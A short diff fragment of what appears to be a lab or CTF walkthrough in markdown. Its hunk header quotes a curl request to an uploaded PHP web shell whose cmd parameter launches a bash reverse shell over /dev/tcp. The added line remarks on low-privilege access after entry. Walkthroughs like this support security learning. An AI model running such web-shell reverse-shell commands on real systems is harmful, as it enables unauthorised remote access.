@@ -192,3 +192,5 @@ curl "http://10.0.5.25/upload/dylwebshell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp
 <img width="803" height="55" alt="image" src="https://github.com/user-attachments/assets/a5dc8e7e-f99b-4867-8aee-95fd7cca234d" />
 
 <img width="515" height="160" alt="image" src="https://github.com/user-attachments/assets/bed48f7b-c15c-4769-8a39-428a87db6221" />
+
+Once in you have complete access to the system with minimal perms but you can find some valuable information for vulnerabilities.
